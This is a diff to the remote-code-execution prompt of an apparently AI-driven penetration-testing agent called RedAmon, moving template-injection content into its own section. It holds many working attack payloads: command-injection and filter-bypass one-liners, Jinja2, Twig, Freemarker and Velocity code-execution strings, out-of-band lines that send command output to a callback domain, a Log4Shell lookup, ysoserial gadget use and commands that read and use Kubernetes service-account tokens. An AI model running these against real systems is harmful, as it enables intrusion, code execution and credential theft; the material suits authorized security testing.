@@ -1,9 +1,10 @@
 """
 RedAmon Remote Code Execution (RCE) Prompts
 
-Black-box workflows for RCE testing across the six classic primitives:
-command injection, server-side template injection (SSTI), insecure deserialization,
-dynamic eval / expression languages, media + document pipeline RCE, and SSRF-to-RCE.
+Black-box workflows for RCE testing: command injection, insecure deserialization,
+media + document pipeline RCE and SSRF-to-RCE. Server-side template injection (SSTI) and
+dynamic eval / expression languages are parts of their own, rendered only while the
+template_injection skill, which owns them, is off.
 
 Synthesis:
 - Strix rce.md: taxonomy, payload matrices, evasion, post-exploitation pivots
@@ -24,19 +25,17 @@ RCE_TOOLS = """
 **CRITICAL: This attack skill has been CLASSIFIED as Remote Code Execution.**
 **You MUST follow the RCE workflow below. Do NOT switch to other attack methods.**
 
-This skill covers the SIX classic RCE primitives:
+This workflow covers these RCE primitives:
 1. OS command injection (shell wrappers, argument injection)
-2. Server-side template injection (SSTI) -- Jinja2, Twig, Freemarker, Velocity, EJS, Thymeleaf
-3. Insecure deserialization -- Java, .NET, PHP, Python, Ruby
-4. Dynamic eval / expression languages -- OGNL, SpEL, MVEL, EL, JS eval, Python exec
-5. Media + document pipelines -- ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
-6. SSRF-to-RCE chains -- gopher://, FastCGI, Redis, internal admin UIs
+2. Insecure deserialization -- Java, .NET, PHP, Python, Ruby
+3. Media + document pipelines -- ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
+4. SSRF-to-RCE chains -- gopher://, FastCGI, Redis, internal admin UIs
 
-**TOOLING (avoids self-inflicted failures):** SSTI / eval / injection payloads are
-full of shell- and URL-hostile characters (`{{ }} $ ' " ; | ( ) < >` and template
-braces). Send them with `execute_code` (Python `requests`, exact string) rather
-than raw `execute_curl`, so the payload reaches the app INTACT instead of being
-mangled by shell quoting or URL parsing. If you do use curl, single-quote the URL
+**TOOLING (avoids self-inflicted failures):** injection payloads are full
+of shell- and URL-hostile characters (`{{ }} $ ' " ; | ( ) < >`). Send them with
+`execute_code` (Python `requests`, exact string) rather than raw `execute_curl`,
+so the payload reaches the app INTACT instead of being mangled by shell quoting or
+URL parsing. If you do use curl, single-quote the URL
 and rely on the wrapper's globbing-off; but `execute_code` is the reliable path
 for brace/quote-heavy payloads.
 
@@ -76,21 +75,6 @@ Aggressive payloads (file write / shell):{rce_aggressive_payloads}
   runs out the clock. The intended sink almost always lives in the app's own logic,
   not in a debug wrapper; an unreachable console is one dead avenue, never the reason
   to stop testing the rest of the surface.
-- BEFORE YOU GIVE UP, WRITE A "FINAL SUMMARY", OR CALL `complete` ON AN UNSOLVED TARGET -- run
-  this blocking self-check; skipping it is the single most common way a SOLVABLE eval/template
-  target is thrown away. (a) If you EVER saw your input evaluated or rendered server-side even
-  once -- a math result, an object repr, ANY reflected value that changed when your payload
-  changed -- then you HAVE a confirmed sink, and you may NOT stop, summarize, or declare defeat
-  until the SCRIPTED object-graph BFS has run to exhaustion from that sink (every root object,
-  PUBLIC attributes AND integer indices, depth at least 5, every leaf grepped for the objective).
-  A give-up written while that traversal queue is unfinished is FORBIDDEN -- go run the sweep
-  instead. (b) If you never confirmed a sink, you have not proven absence, you have merely not
-  finished DISCOVERY: you MUST first run the full engine-identification matrix (a non-49 `7*7` is
-  Jinja-only and rules out NOTHING -- confirm with an object/variable-reflection probe) and
-  mechanically drive any multi-step / stateful flow all the way to its rendered artifact before
-  concluding "not reflected". Only once BOTH branches are genuinely on record in your transcript
-  may you report a target as unsolved. Running low on iterations is a reason to SCRIPT the
-  remaining sweep in one harness, never a reason to stop early with the queue unfinished.
 
 ---
 
@@ -108,12 +92,12 @@ MATCH (i:IP {{address:'<target_ip>'}})-[:HAS_PORT]->(p:Port)-[:RUNS_SERVICE]->(s
 ```
 
 The Technology node is critical -- it tells you which RCE primitive to prioritize:
-- Java / Spring / Struts / WebLogic -> deserialization, OGNL/SpEL
+- Java / Spring / Struts / WebLogic -> deserialization
 - PHP / Laravel / WordPress / Drupal -> unserialize, command_exec wrappers
-- Python / Flask / Django / Jinja2 -> SSTI, pickle, subprocess
-- Node.js / Express / Next.js -> eval, template engines (EJS/Pug), child_process
-- Ruby / Rails -> ERB SSTI, Marshal.load, system()
-- .NET / ASP.NET -> ViewState, BinaryFormatter, MVEL
+- Python / Flask / Django -> pickle, subprocess
+- Node.js / Express / Next.js -> child_process
+- Ruby / Rails -> Marshal.load, system()
+- .NET / ASP.NET -> ViewState, BinaryFormatter
 
 If the graph has parameter and tech data, skip discovery and jump to Step 3 with a
 ranked sink list. If the graph is sparse, do Step 2 first.
@@ -122,7 +106,7 @@ ranked sink list. If the graph is sparse, do Step 2 first.
 
 ### Step 2: Surface candidate sinks (execute_curl + execute_playwright)
 
-Map the request surface to the six primitives. For each parameter found in recon
+Map the request surface to the primitives. For each parameter found in recon
 or rendered by the page, classify its likely sink class:
 
 ```
@@ -134,9 +118,6 @@ Look for:
 - **CMD candidates:** params named `cmd`, `host`, `ip`, `addr`, `domain`, `url`,
   `target`, `file`, `name`, `path`, `query`, `q`, `lookup`, `ping`, `dns`, `exec`,
   `run`, `action`. Endpoints like `/diagnostic`, `/ping`, `/lookup`, `/admin/run`.
-- **SSTI candidates:** params reflected in HTML, especially in error pages, email
-  templates, or PDF generators. Look for `?name=`, `?greeting=`, `?subject=`,
-  `?template=`, file conversion endpoints.
 - **Deserialization candidates:** cookies/headers ending in `=` (base64), Java
   ViewState, ASP.NET `__VIEWSTATE`, PHP serialized blobs (`O:` or `a:` prefix),
   Python pickle markers (`\\x80\\x04`).
@@ -197,21 +178,25 @@ Do not attempt multiple primitives in parallel -- the WAF will fingerprint and b
 Tool: **commix** (already in kali_shell). Best for fast first-pass automation.
 
 ```
-kali_shell({{"command": "commix -u 'http://TARGET/path?param=test*' --batch --level=2 --technique=tcfo --time-sec=2"}})
+kali_shell({{"command": "commix -u 'http://TARGET/path?param=test*' --batch --level=2 --technique=ct --time-sec=2"}})
 ```
 
-`*` marks the injection point. Techniques: `t`=time, `c`=classic, `f`=file-write,
-`o`=output. Stop at `level=2` initially; only escalate to 3 if WAF blocks 1-2.
+`*` marks the injection point. Techniques: `c`=classic (output in the page), `t`=time. Always name them:
+`f`, which a call without `--technique` also uses, writes files on the target. commix cannot test a
+parameter named `host`: test that one by hand. Stop at `level=2` initially; only escalate to 3 if WAF
+blocks 1-2.
 
 For POST data:
 ```
-kali_shell({{"command": "commix -u 'http://TARGET/submit' --data='name=test*&csrf=ABC' --batch --level=2"}})
+kali_shell({{"command": "commix -u 'http://TARGET/submit' --data='name=test*&csrf=ABC' --batch --level=2 --technique=ct"}})
 ```
 
 For headers (User-Agent, Cookie, Referer):
 ```
-kali_shell({{"command": "commix -u 'http://TARGET/' --headers='User-Agent: Mozilla/5.0*' --batch"}})
+kali_shell({{"command": "commix -u 'http://TARGET/' --user-agent='Mozilla/5.0*' --batch --technique=ct"}})
 ```
+In its place: `--cookie='name=test*'`, `--referer='http://TARGET/*'`, or `--headers='X-Name: test*'` for any
+other header (`--headers` with `User-Agent` tests nothing).
 
 If commix detects injection, capture the technique and the captured shell context
 (uid, hostname). Move to Step 5 (fingerprinting).
@@ -220,202 +205,15 @@ If commix fails BUT your manual time-based oracle (Step 3A) succeeded, the WAF i
 likely blocking commix's payload format. Drop to manual `execute_curl` payloads
 from `RCE Payload Reference` -> "Command Injection".
 
-#### 4B. SSTI (when parameter is reflected and tech is template-driven)
+If neither finds anything and the value goes to a program (git, curl, tar, a converter), it may be read as
+an option: the section ARGUMENT INJECTION, when it is in this prompt.
 
-Tool: **sstimap** (already in kali_shell). Auto-detects 17 template engines.
-
-```
-kali_shell({{"command": "sstimap -u 'http://TARGET/path?param=*' --crawl 0"}})
-```
-
-For POST:
-```
-kali_shell({{"command": "sstimap -u 'http://TARGET/submit' --data 'name=*' -X POST"}})
-```
-
-If sstimap reports an engine + injection point, take the suggested PoC and re-run
-manually via execute_curl to capture the exact payload form.
-
-If sstimap fails but you suspect SSTI (param reflected in HTML, framework hints
-present), drop to manual probes. Fingerprint the ENGINE first -- there is NO
-universal SSTI oracle:
-
-- **Arithmetic-evaluating engines** (Jinja2, Twig, Freemarker, Velocity, ERB,
-  Smarty, Mako) evaluate a math probe to `49` (Jinja2 `{{{{7*7}}}}`, Freemarker
-  `${{7*7}}`, ERB `<%= 7*7 %>`). Math evaluating -> SSTI confirmed.
-- **When template DELIMITER characters are FILTERED (`{{` `}}` `%` `$` `<` `>` rejected --
-  e.g. a `400`/"forbidden characters" the instant you send one):** a blocked delimiter is
-  NOT evidence of "no SSTI," and it is NOT a reason to abandon the parameter or fall back
-  to SQLi/other classes. Consider that your input may land INSIDE a template construct the
-  application ALREADY wrote, where the engine's delimiters already surround the injection
-  point -- in which case you must NOT add your own delimiters at all. Test that hypothesis
-  DELIMITER-FREE: send a bare, neutral expression -- a simple arithmetic or boolean
-  placeholder such as `A op B` -- that contains NONE of the filtered characters, alongside
-  a plain-literal control, and DIFF THE WHOLE RESPONSE between them: body content,
-  structure, length, status code, error text, and timing. ANY difference that tracks the
-  COMPUTED value rather than the characters you typed is evidence the input was evaluated;
-  do not assume the effect surfaces in any one place -- inspect the entire response and its
-  shape, not a single field. Confirm on the exact sink/URL/method you will exploit. Only
-  after a delimiter-free bare probe is ALSO inert there may you write the endpoint off.
-  Filtered delimiters mean "try delimiter-free," never "give up on the vector."
-- **Logic-less / sandboxed engines** (Django templates, Handlebars, Mustache,
-  Liquid, Go text/template) do NOT compute `7*7`; they render empty, echo it, or
-  raise a template error the app may swallow into a blank page/redirect. A probe
-  that does NOT return `49` is therefore NOT evidence of "not SSTI" -- it may be
-  the WRONG probe for THIS engine. Confirm these by the engine's own variable/tag
-  facility: render something the engine exposes and diff against a control (e.g.
-  Django `{{% debug %}}`, but ONLY when `DEBUG=True` and the debug context processor
-  is on -- on a production app it renders nothing). What a confirmed injection yields
-  is engine- and target-dependent -- sometimes code execution, sometimes only data
-  already in scope. Both are valid outcomes; pursue whichever the engine and objective
-  actually allow. Do not assume a readable secret is present, and do not assume RCE is
-  reachable.
-  **MANDATORY positive canary before you ever write off a sandboxed sink.** An inert
-  arithmetic probe (the 7*7 probe not returning 49) proves NOTHING on these engines, so do NOT
-  stop there and do NOT default to it. To decide eval-vs-no-eval you MUST render something
-  GUARANTEED to be in scope and inspect HOW it comes back: pick a root object your recon shows
-  the context exposes (in most web frameworks the request object is always present), render it
-  BARE, and read the output. If it returns as an OBJECT / structure repr (a type name, an
-  address, a container's contents) the expression WAS evaluated -> sink CONFIRMED; if your exact
-  source text returns verbatim (your delimiters echoed unchanged) it was not. Run this positive
-  object-render canary on the SAME sink/URL/method you will exploit, and run it BEFORE ever
-  concluding "renders literally / not a sink." Never let an arithmetic-only probe -- or a value
-  echoed on some OTHER page -- stand in for this check. Only after this positive canary is inert
-  on the exact sink may you move on from it.
-  See "Logic-less / sandboxed engines" in `RCE Payload Reference`.
-- **Oracle discipline -- SSTI confirmation is MONOTONIC.** The MOMENT any probe returns a
-  positive evaluation signal on a sink -- an engine object rendered as its repr (a framework
-  request/response/session/config object printing as its `<... object ...>` form), a computed
-  arithmetic result, or a context variable resolving to its value -- that sink is CONFIRMED
-  injectable: record it and move to extraction on THAT sink. A LATER probe that renders empty
-  or inert (an engine comment that strips to nothing, a tag/char the filter removed, a payload
-  the sandbox silently ignores) is AMBIGUOUS: empty output is NOT proof of "no evaluation," and
-  it MUST NOT retract, downgrade, or "rule out" a sink that already produced a positive. Do not
-  let an inert probe talk you out of a sink that has evaluated. And ALWAYS run the oracle on the
-  EXACT sink/URL/method you will exploit -- a literal render on one page (e.g. a value echoed
-  verbatim elsewhere) says nothing about a different endpoint that compiles the value as a
-  template; never generalize a "no eval" verdict across sinks.
-- **Sink commitment -- do NOT diffuse across sinks.** Once ONE sink is CONFIRMED (per the
-  oracle above), STOP hunting for other injection points and EXTRACT from that sink to
-  exhaustion first -- only one working sink is ever needed, and finding "no eval" on other
-  parameters/pages/endpoints is NOT progress. From the confirmed sink, run the object-graph
-  walk as a SYSTEMATIC breadth-first sweep, not scattered one-off guesses:
-    1. list every ROOT object the render exposes by printing each one;
-    2. for each, print its PUBLIC attribute / index names (dump the object, read what it shows);
-    3. breadth-first, descend ONE public hop and print the result, diffing each;
-    4. QUEUE any child that looks like configuration, secret, cryptographic, serializer, or
-       storage/connection state for a deeper hop;
-    5. keep a written list of which object.path you have already expanded, so you never re-walk
-       one and never quit while the queue is non-empty;
-    6. continue until the target datum (a signing key, a config value, a credential, the flag)
-       surfaces. You have NOT exhausted a confirmed sink until every reachable public path is
-       printed -- do not abandon it to go re-hunt sinks.
-- **Deferred / stateful sinks:** the render may happen on a LATER request than
-  the one you inject on (welcome/confirmation pages, generated emails/PDFs,
-  dynamically-built JS/CSS, multi-step wizards). Carry the session forward and
-  drive the ENTIRE flow to its rendered artifact before concluding "not
-  reflected." For a directly-reflected sink you can conclude from the injection
-  response itself; but where the sink COULD be stateful/deferred, absence of
-  reflection on the injection request alone does not rule SSTI out.
-  - **Drive stateful/multi-step flows mechanically:** use a SESSION-PERSISTING client
-    (`execute_code` with a python requests.Session / cookie jar), NOT independent one-off
-    `execute_curl` calls -- every step depends on the cookies and CSRF/anti-forgery token
-    the previous step set. Before each step's POST, re-fetch that step's page and re-extract
-    the FRESH token plus any hidden/state-carrying fields from its HTML, then submit. A step
-    that keeps "redirecting back to the start" means server-side state was lost: fix the
-    session/cookie/token handling -- do NOT conclude the flow is unreachable and abandon the
-    vector. This tooling failure is the single most common reason a real stateful SSTI is
-    wrongly written off.
-  - **Seed-then-render:** when the value you control is STORED at one step and re-rendered at
-    another, place the payload in the EARLIEST field that gets stored (expect input filters
-    THERE), then request the LATER view that re-renders it -- the injection fires, and your
-    proof appears, on the RE-RENDER request (often a GET), not on the step you submitted to.
-    Enumerate every view/method that could re-render a stored value.
-- **GATE -- a confirmed sink of ONE class does NOT close the other classes on the SAME
-  input; finish the stored-render matrix before you downgrade.** One input can be several
-  sinks at once. Observing that a value is reflected in a browser-executable context (an
-  HTML/JS reflection -- an XSS sink) does NOT establish that it is "only" XSS: the identical
-  stored value can ALSO be compiled by a server-side template engine, deserialized, or
-  concatenated into a query. It is a recurring, run-losing mistake to let a client-side (or
-  any other) positive TALK YOU OUT OF a server-side-injection hypothesis on the same value --
-  they are not mutually exclusive, and confirming one is not evidence against another. You may
-  NOT reclassify a value as "just XSS / not a template sink" or move off it until the
-  STORED-RENDER MATRIX below has come back inert on EVERY downstream view:
-    1. Seed a positive object-render canary (render a root object the context exposes and read
-       its repr -- NOT an arithmetic-only probe, which proves nothing on sandboxed engines) in
-       the EARLIEST field where the value is stored.
-    2. Then request EVERY downstream view that could re-render that stored value -- the
-       follow-up/confirmation view, any profile/summary/detail page, generated artifacts
-       (emails/PDFs/exports), and a fresh re-GET of the same step -- NOT only the immediate
-       response to the request you submitted on.
-    3. Diff EACH rendered view against a control seed for an evaluation signal.
-  Absence of evaluation on the submission response alone is NOT a negative; on stateful/
-  deferred sinks the render is routinely deferred to a later view. Only after the FULL matrix
-  is inert on every downstream view may you drop the template-injection hypothesis for that
-  input. Record which views you fetched; "it looked like XSS" is not grounds to skip the matrix.
-
-#### 4B-bis. Filter / WAF bypass for character-restricted template sinks
-
-A confirmed template sink often sits behind an INPUT blacklist and/or an OUTPUT check.
-Do NOT conclude "SSTI is dead" because your first canonical payload is rejected -- the
-engine is still compiling your input; you only need syntax that AVOIDS the blocked
-tokens. Work it as a constraint-satisfaction problem, not a fixed recipe:
-
-1. **Map the constraint first (measure, never guess).** Probe each structural
-   metacharacter in isolation (`{{{{`, `}}}}`, `{{%`, `%}}`, `_`, `.`, `[`, `]`, `|`, `(`,
-   `'`, `"`, `~`) and record which ones the app rejects and with what message. Note any
-   OUTPUT validation too (e.g. the reflected field must stay numeric or match a regex).
-   You now know EXACTLY which syntax you must route around -- discovered from the target,
-   never assumed.
-2. **Output braces (`{{{{ }}}}`) blocked -> emit another way.** Expression braces are only
-   ONE way an engine produces output. If they are filtered, obtain output via:
-   - a statement/tag construct the engine still renders (Jinja/Twig `{{% ... %}}`,
-     ERB `<% ... %>`), combined with SHADOWING a variable the template already emits on
-     its own -- reassign that in-scope name so the template's OWN output expression
-     carries your value out;
-   - an engine debug/dump tag, or an error-based leak (force your value into an exception
-     message the app echoes back);
-   - a stored-then-rendered field (see 4B "seed-then-render") whose LATER view emits it.
-3. **Dot (`.`) blocked -> attribute access without dots.** Use the engine's attribute
-   filter (`|attr('NAME')`) or its map/lookup helpers instead of dotted access.
-4. **Subscript (`[` `]`) blocked -> index without brackets.** Reach items via
-   `|attr('...')(k)` forms, `|first`/`|last`/`|map`/`|list` filters, slicing helpers, or
-   methods reached through the attribute filter.
-5. **Underscore (`_`) blocked -> build reserved names without a literal `_`.** Compose the
-   character from a string escape or concatenation the engine evaluates (hex/unicode
-   escapes inside a string literal, `~`-concatenation, `chr()`-style helpers) so the
-   blocked byte never appears in your INPUT while the engine still resolves the name.
-6. **Satisfy the OUTPUT check.** If the reflected field is validated, keep THAT field
-   compliant (e.g. leave it numeric) and route your real output to a DIFFERENT part of
-   the response -- a shadowed variable, a second injected field, or an error string --
-   so the check passes while your data still lands in the body.
-
-Every concrete gadget above is a PLACEHOLDER: the exact global/object, the exact escape,
-and the exact emit path are target-specific -- derive them from step 1's constraint map
-and the engine's own object graph (the 4B breadth-first extraction walk), never from a
-memorised payload. A blacklist that blocks the "textbook" chain is a signal to enumerate
-the SURVIVING syntax, not to abandon the class.
-
-#### 4C. Insecure deserialization (CONDITIONAL on `RCE_DESERIALIZATION_ENABLED`)
+#### 4B. Insecure deserialization (CONDITIONAL on `RCE_DESERIALIZATION_ENABLED`)
 
 Only if `RCE_DESERIALIZATION_ENABLED`=True AND you identified a deserialization
 candidate in Step 2. Follow the **Deserialization Workflow** section below.
 
-#### 4D. Eval / expression-language
-
-Less common but high-impact. Probe pattern (URL-encoded as needed):
-
-```
-?expr=1%2B1                                        -> reflects 2 = arithmetic eval
-?expr=__import__('os').popen('id').read()          -> Python eval/exec
-?expr=Runtime.getRuntime().exec('id')              -> Java OGNL/SpEL
-?lang=javascript&code=process.mainModule.require('child_process').execSync('id')
-                                                    -> Node.js vm/eval
-```
-
-Confirm via output reflection or OOB.
-
-#### 4E. Media-pipeline RCE (only when file upload exists)
+#### 4C. Media-pipeline RCE (only when file upload exists)
 
 Generate a malicious file, upload via execute_curl multipart, observe processing:
 
@@ -436,7 +234,7 @@ kali_shell({{"command": "echo '\\\\\\\\immediate\\\\\\\\write18{{id > /tmp/o}}' 
 
 Trigger the conversion via the upload endpoint, then check OOB for callback.
 
-#### 4F. SSRF to RCE chain
+#### 4D. SSRF to RCE chain
 
 When you already have SSRF (or detect it during Step 4 probing), pivot to RCE
 through internal services. Most reliable chains:
@@ -502,12 +300,12 @@ proof (Data Extraction Proven) and a critical-severity finding.
 
 {rce_aggressive_block}
 
-### Step 8: Long-running exploitation (commix/sstimap >120s)
+### Step 8: Long-running exploitation (commix >120s)
 
-When commix or sstimap exceeds 120s, run in background and poll:
+When commix exceeds 120s, run in background and poll:
 
 ```
-kali_shell({{"command": "commix -u 'http://TARGET/path?param=test*' --batch --level=3 > /tmp/commix.log 2>&1 & echo $!"}})
+kali_shell({{"command": "commix -u 'http://TARGET/path?param=test*' --batch --level=3 --technique=ct > /tmp/commix.log 2>&1 & echo $!"}})
 kali_shell({{"command": "tail -50 /tmp/commix.log"}})
 kali_shell({{"command": "ps -p SAVED_PID >/dev/null && echo RUNNING || echo DONE"}})
 ```
@@ -515,8 +313,8 @@ kali_shell({{"command": "ps -p SAVED_PID >/dev/null && echo RUNNING || echo DONE
 ### Step 9: Reporting requirements
 
 The final report MUST contain:
-- **Sink class** (one of: command_injection / SSTI / deserialization / eval / media_pipeline / ssrf_to_rce)
-- **Primitive** (e.g. `;sleep 1` shell-metachar, Jinja2 math probe, PHP `O:` unserialize)
+- **Sink class** (one of: command_injection / deserialization / media_pipeline / ssrf_to_rce)
+- **Primitive** (e.g. `;sleep 1` shell-metachar, PHP `O:` unserialize)
 - **Oracle used** (timing / OOB DNS / output reflection)
 - **Level reached** (1=injection point, 2=structure controlled, 3=data extracted, 4=critical impact)
 - **Execution context** (uid, hostname, container/host, OS)
@@ -535,7 +333,8 @@ The final report MUST contain:
 
 A finding below Level 3 with NO bypass attempts is a **FALSE POSITIVE** -- do NOT
 report it. Only report Level 3+ as exploited; Level 1-2 with documented external
-blockers (auth, infra) report as POTENTIAL.
+blockers (auth, infra) report as POTENTIAL. This is about calling a finding exploited: a recon
+lead is recorded as soon as it has the proof its own section asks for, at Level 1.
 
 ### False positive gate
 
@@ -549,14 +348,6 @@ Before classifying a finding, verify:
   noise on a slow/proxied target, while a `sleep 5` should stand out far beyond it.
   Judge against the observed noise floor, not a fixed cutoff, and prefer a longer sleep
   to separate signal from jitter when the margin is tight.
-- For SSTI on an arithmetic-evaluating engine: did `7*7` produce 49 (or `7*'7'`
-  produce string repetition)? Just reflecting the literal probe text is NOT SSTI
-  -- the engine must evaluate it. But do NOT invert this into "no 49 means no
-  SSTI": on a logic-less/sandboxed engine (Django templates, Handlebars,
-  Mustache, Liquid, Go) `7*7` never computes, yet a rendered context variable or
-  a `{{% debug %}}`-style context dump straight from the engine IS confirmed SSTI
-  (data disclosure). Confirm by the engine's own facility, and drive stateful
-  sinks to their deferred render before declaring the class dead.
 """
 
 
@@ -696,12 +487,6 @@ random subdomains will NOT route back.
 ; powershell -c Resolve-DnsName ($env:USERNAME + '.REGISTERED_DOMAIN')
 ```
 
-**SSTI engines that block backticks (use language-native HTTP):**
-```
-{{config.update(__import__('os').popen('curl http://REGISTERED_DOMAIN/$(id|base64 -w0)').read())}}   (Jinja2)
-${<#assign x="freemarker.template.utility.Execute"?new()>${x("curl http://REGISTERED_DOMAIN/")}}     (Freemarker)
-```
-
 **Java deserialization (URLDNS gadget = pure DNS oracle, no payload exec):**
 ```
 ysoserial URLDNS http://REGISTERED_DOMAIN > /tmp/payload.bin
@@ -766,7 +551,7 @@ Magic bytes:
 
 ### Java deserialization (ysoserial)
 
-`ysoserial` is preinstalled in kali_shell (`/usr/bin/ysoserial`). Generate a
+`ysoserial` is preinstalled in kali_shell (`/usr/local/bin/ysoserial`). Generate a
 gadget chain matching the target's classpath. Common chains and when to use them:
 
 | Chain | Library required on target | Typical apps |
@@ -778,7 +563,6 @@ gadget chain matching the target's classpath. Common chains and when to use them
 | `CommonsBeanutils1` | commons-beanutils | Spring stack |
 | `Spring1` | spring-core | Spring Boot apps |
 | `Hibernate1` / `Hibernate2` | hibernate | JPA / Hibernate apps |
-| `JRE8u20` | none | Native JDK 8 only (rare success) |
 | `Click1` | Apache Click | Legacy Click framework |
 
 Workflow:
@@ -944,12 +728,8 @@ $(id)
 ${IFS}id                                 (IFS-spaced; bypasses space filters)
 ```
 
-Argument injection (when input lands in a CLI flag):
-```
---output=/tmp/x ; id
-" --version "; id; "
--oProxyCommand=`id`             (ssh client argument injection)
-```
+Argument injection (the input becomes an option of a program, no shell): the section ARGUMENT INJECTION
+of this prompt. When it is not there, these rules allow no probe: record the field as a lead.
 
 Path / builtin confusion:
 ```
@@ -1011,72 +791,456 @@ UAC-aware quote bypass:
 ")&whoami&("
 ```
 
-### SSTI by engine
+### WAF bypass quick reference
 
-**Jinja2 (Python: Flask, Django when configured)**
-```
-{{7*7}}                                    -> 49
-{{7*'7'}}                                  -> 7777777
-{{config}}                                 -> dumps Flask config (often has SECRET_KEY)
-{{config.items()}}
-{{''.__class__.__mro__[1].__subclasses__()}}
-{{cycler.__init__.__globals__.os.popen('id').read()}}
-{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
-{{lipsum.__globals__.os.popen('id').read()}}
-```
+| Technique | Example | Use when |
+|-----------|---------|----------|
+| URL encode | `%3B%69%64` for `;id` | Special chars blocked |
+| Double URL | `%253B%2569%2564` | Single-decode WAF |
+| Unicode | `\\u003bid` (in JS context) | Unicode-aware filter |
+| Comment break | `i/**/d` (in SQL) | Keyword blacklist |
+| Glob expand | `/???/??t` for `/bin/cat` | `/etc/`, `cat` blacklisted |
+| Wildcard binary | `/bin/c?t` | Char-level blacklist |
+| Base64 stager | `echo Y2F0... | base64 -d | sh` | All cmd chars blocked |
+| Variable | `a=ca;b=t;$a$b /etc/passwd` | Keyword blacklist |
+| Reverse string | `$(rev<<<'i d')` | Heuristic content match |
+| Hex escape | `$'\\x69\\x64'` | Char-level filter |
+| Tab / CR | `%09`, `%0d` instead of space | Space-only stripping |
 
-**Twig (PHP)**
-```
-{{7*7}}                                    -> 49
-{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}
-{{['id']|filter('system')}}
-{{['id']|map('system')|join(',')}}
-```
+### CVE / N-day RCE quick checks (run via execute_nuclei FIRST)
 
-**Freemarker (Java)**
 ```
-${7*7}                                                                                  -> 49
-<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
-<#assign value="freemarker.template.utility.ObjectConstructor"?new()>${value("java.lang.ProcessBuilder",["/bin/sh","-c","id"]).start()}
+execute_nuclei({"args": "-u http://TARGET -tags rce,oast -severity critical,high -timeout 10"})
+execute_nuclei({"args": "-u http://TARGET -tags log4j -timeout 10"})            # Log4Shell
+execute_nuclei({"args": "-u http://TARGET -tags spring4shell -timeout 10"})      # Spring4Shell
+execute_nuclei({"args": "-u http://TARGET -tags struts -timeout 10"})            # Struts OGNL
 ```
 
-**Velocity (Java)**
+Common patterns to check manually:
+- **Log4Shell (CVE-2021-44228):** `${jndi:ldap://REGISTERED_DOMAIN/x}` in any header
+  (User-Agent, Referer, X-Forwarded-For, X-Api-Version), URL param, or POST body.
+- **Spring4Shell (CVE-2022-22965):** Spring-MVC binding -> class.module.classLoader.*
+  POST `class.module.classLoader.URLs[0]=...`.
+- **CVE-2017-5638 (Struts S2-045):** `Content-Type` header with `%{(#cmd='id')...}`.
+- **Ghostscript -dSAFER bypass:** any pre-2018 Ghostscript on PDF/PS uploads.
+- **ImageMagick MSL/MVG (ImageTragick):** convert any user image with crafted MVG.
+
+### Container / Kubernetes RCE pivots (post-Level-3)
+
+Run only after confirming the target IS containerized via Step 5:
+
 ```
-#set($x="")##
-#set($rt=$x.class.forName("java.lang.Runtime"))##
-#set($chr=$x.class.forName("java.lang.Character"))##
-#set($str=$x.class.forName("java.lang.String"))##
-#set($ex=$rt.getMethod("exec",[$str]).invoke($rt.getMethod("getRuntime").invoke(null),"id"))
-$ex.waitFor()
+;ls -la /.dockerenv
+;cat /proc/1/cgroup | grep -E 'docker|kubepods'
 ```
 
-**EJS (Node.js)**
+Container indicators -> attempt:
+
 ```
-<%= global.process.mainModule.require('child_process').execSync('id') %>
-<%= 7*7 %>                                    -> 49 (probe)
+# docker.sock mounted in container
+;test -S /var/run/docker.sock && echo MOUNTED
+
+# k8s service account
+;cat /var/run/secrets/kubernetes.io/serviceaccount/token
+;cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
+;curl -k -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" \\
+  https://kubernetes.default.svc/api/v1/namespaces/$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)/pods
+
+# kubelet on host (10250 read-only port deprecated; 10250 still serves /pods)
+;curl -k https://NODE_IP:10250/pods
+
+# Privileged container check
+;capsh --print 2>/dev/null | grep -i 'cap_sys_admin\\|cap_net_admin\\|cap_dac_'
 ```
 
-**Handlebars (Node.js)**
+Document the escape vector found WITHOUT executing it unless `RCE_AGGRESSIVE_PAYLOADS`
+is True.
+"""
+
+
+# =============================================================================
+# TEMPLATES AND EXPRESSION LANGUAGES (appended raw, single braces)
+# =============================================================================
+# The template_injection skill owns this class. While it is off, or cannot render for want of
+# execute_curl, rce gets RCE_SSTI_EL, RCE_SSTI_EL_OOB and RCE_SSTI_EL_REFERENCE; else the pointer.
+# What runs a command on the target sits under a "### Command forms" heading, always the last
+# section of its part: test_skill_rce.py scans everything before it.
+
+RCE_SSTI_EL = r"""
+## TEMPLATES AND EXPRESSION LANGUAGES
+
+Two more primitives of this skill. While this section is in your prompt the class is yours, and so
+are recon's `template_injection` leads: stay in this skill for them. Read these steps with Steps 1,
+2 and 4 of the workflow above:
+
+5. Server-side template injection (SSTI) -- Jinja2, Twig, Freemarker, Velocity, EJS, Thymeleaf
+6. Dynamic eval / expression languages -- OGNL, SpEL, MVEL, EL, JS eval, Python exec
+
+**Find and confirm this class WITHOUT a command on the target.** The oracle of Step 3 is here a
+product only the server could compute. The delay, callback and `id` payloads of Step 3 each run a
+command: do not use them for this class.
+- For every try take two new numbers from `execute_code`:
+  `import random; a, b = random.sample(range(1001, 9999), 2); print(a, b, a*b)`. Below, `A*B`
+  stands for the two numbers and `P` for their product.
+- P in the raw answer where you sent `A*B`, twice with different numbers: the sink is CONFIRMED
+  (Level 1). `7*7` is only for telling engines apart: 49 stands on too many pages to prove it.
+- Never run `sqlmap --ssti`, sstimap without `-e eval_generic`, or nuclei's SSTI templates as a
+  set: each one runs a shell command on the target to prove itself.
+- A lead of recon ends with its proof: P twice, the name of the engine, one record with its id.
+  No command and no extraction for it. Do every lead first. "BEFORE YOU GIVE UP", "Sink
+  commitment" and the object walk below are for a sink you go on with after that.
+- Commands begin at Step 5, on a confirmed sink, under this project's settings and phase rules.
+
+**Add to Step 1 (what the Technology node suggests):** Java / Spring / Struts / WebLogic -> OGNL/SpEL;
+Python / Flask / Django / Jinja2 -> SSTI; Node.js / Express / Next.js -> eval, template engines
+(EJS/Pug); Ruby / Rails -> ERB SSTI; .NET / ASP.NET -> MVEL.
+
+**Add to Step 2:**
